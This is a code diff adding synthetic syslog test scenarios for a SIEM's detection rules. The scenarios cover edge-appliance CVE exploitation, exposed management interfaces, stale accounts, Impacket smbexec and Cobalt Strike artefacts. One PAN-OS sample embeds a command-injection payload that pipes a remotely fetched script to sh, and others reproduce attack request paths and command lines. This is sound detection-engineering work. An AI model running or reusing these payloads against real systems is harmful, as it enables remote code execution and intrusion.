@@ -439,6 +439,27 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1562.001", desc: "Endpoint agent's previous run left no clean-shutdown marker", line: "<13>Jul  2 11:20:00 lnx01 exsiem-agent: Agent self-protection: previous run terminated unexpectedly — no clean-shutdown marker (possible kill -9 or crash)" },
   { technique: "T1552.005", desc: "Instance metadata reachable without a session token (IMDSv1)", line: "<13>Jul  2 11:22:00 ec2-web01 exsiem-agent: Cloud posture: EC2 instance i-0a1b2c3d4e5f has IMDSv1 ENABLED (metadata reachable without a session token) — an SSRF could steal the 'app-prod-role' role credentials. Set HttpTokens=required (IMDSv2-only)." },
 
+  // ── Twelfth pass: how an attacker gets IN ─────────────────────────────────
+  // Nobody phishes a company of thirty when the VPN appliance is unpatched, so
+  // this pass is the edge-device CVEs plus the exposed-management-surface rules.
+  // Every CVE rule in the library had the same defect: it asked the appliance to
+  // name its own CVE number. A FortiGate writes a logid and a msg; an Ivanti
+  // writes an op and an arg; sshd writes "Timeout before authentication". None
+  // of them has ever written "CVE-2024-…", so those rules could only fire on a
+  // threat-intel feed quoting itself — never on the box being exploited.
+  { technique: "T1190", desc: "Fortinet SSL VPN out-of-bounds write (CVE-2024-21762)", line: '<190>date=2026-08-03 time=12:00:00 devname="fg-100f" devid="FG100F" logid="0101039426" type="event" subtype="vpn" level="alert" action="ssl-login-fail" remip=203.0.113.9 tunneltype="ssl-web" msg="SSL VPN chunked encoding overflow blocked, /remote/hostcheck_validate" reason="buffer overflow"' },
+  { technique: "T1190", desc: "PAN-OS GlobalProtect command injection (CVE-2024-3400)", line: '<14>Aug  3 12:00:00 pa-440 1,2026/08/03 12:00:00,0123,THREAT,vulnerability,2562,2026/08/03 12:00:00,203.0.113.9,10.0.0.5,,,rule1,,,ssl,vsys1,untrust,trust,ethernet1/1,GlobalProtect,,SESSID=/../../../opt/panlogs/tmp/device_telemetry/hour/aaa`curl 203.0.113.9/p.sh|sh`' },
+  { technique: "T1190", desc: "ConnectWise ScreenConnect auth bypass (CVE-2024-1709)", line: '<14>Aug  3 12:00:00 sc01 nginx: 203.0.113.9 - - "GET /SetupWizard.aspx/anything HTTP/1.1" 200 4120 "-" "python-requests/2.32.3"  then POST /Services/PageService.ashx/CreateUser' },
+  { technique: "T1190", desc: "Ivanti Connect Secure stack overflow (CVE-2025-0282)", line: '<14>Aug  3 12:00:00 ics01 ive: id=firewall time="2026-08-03 12:00" pri=1 fw=ics01 proto=https src=203.0.113.9 op=POST arg="/dana-na/auth/url_default/welcome.cgi" result="IF-T/TLS clientCapabilities buffer overflow" msg="unauthenticated stack overflow attempt"' },
+  { technique: "T1190", desc: "OpenSSH regreSSHion RCE attempt (CVE-2024-6387)", line: '<86>Aug  3 12:00:00 web01 sshd[912]: Timeout before authentication for 203.0.113.9 port 51234  — 412 LoginGraceTime timeouts in 60s from one source, SIGALRM race' },
+  { technique: "T1133", desc: "Management interface reachable from the internet", line: '<14>Aug  3 12:00:00 fw01 %ASA-6-302013: Built inbound TCP connection 991 for outside:203.0.113.9/51234 to inside:10.0.0.9/8443 (mgmt web UI) — management interface exposed to 0.0.0.0/0' },
+  { technique: "T1190", desc: "Elasticsearch index read with no authentication", line: '<14>Aug  3 12:00:00 es01 elasticsearch: [o.e.r.RestController] 203.0.113.9 GET /_all/_search?size=10000 200 — no authentication configured, 41200 documents returned' },
+  { technique: "T1078.001", desc: "BMC console session over cipher suite zero", line: '<14>Aug  3 12:00:00 bmc01 ipmi: Session opened for user ADMIN from 203.0.113.9 channel=lan cipher=0 privilege=ADMINISTRATOR' },
+  { technique: "T1078.003", desc: "Terminated employee's account still authenticating", line: '<13>Aug  3 12:00:00 DC01 Microsoft-Windows-Security-Auditing: 4624 An account was successfully logged on. Account Name: j.leaver Logon Type: 3 Source Network Address: 203.0.113.9  — HR status: terminated 2026-07-30, account not disabled' },
+  { technique: "T1021.002", desc: "Impacket smbexec artefacts on the victim", line: '<13>Aug  3 12:00:00 FS01 Sysmon: Process Create: CommandLine: cmd.exe /Q /c cd \\\\ 1> \\\\\\\\127.0.0.1\\\\ADMIN$\\\\__1754220000.12 2>&1 ParentImage: C:\\\\Windows\\\\System32\\\\services.exe  service BTOBTO created' },
+  { technique: "T1071.001", desc: "Cobalt Strike named pipe on a workstation", line: '<13>Aug  3 12:00:00 WIN01 Sysmon: EventID=17 Pipe Created: PipeName: \\\\postex_ssh_a4f2 Image: C:\\\\Windows\\\\System32\\\\dllhost.exe User: NT AUTHORITY\\\\SYSTEM' },
+  { technique: "T1074.002", desc: "Data staged in one archive before exfiltration", line: '<13>Aug  3 12:00:00 FS01 Sysmon: File created: TargetFilename: C:\\\\Windows\\\\Temp\\\\staging\\\\corp-finance.7z  size 4120000000 — 8412 files from D:\\\\Shares\\\\Finance collected into one archive by C:\\\\Users\\\\Public\\\\7z.exe' },
+
   // ── Five paid off the UNTESTED worklist ───────────────────────────────────
   // Withdrawing four duplicate agent rules took five lines out of this file with
   // them. Rather than lower the floor by five, five rules that had never been
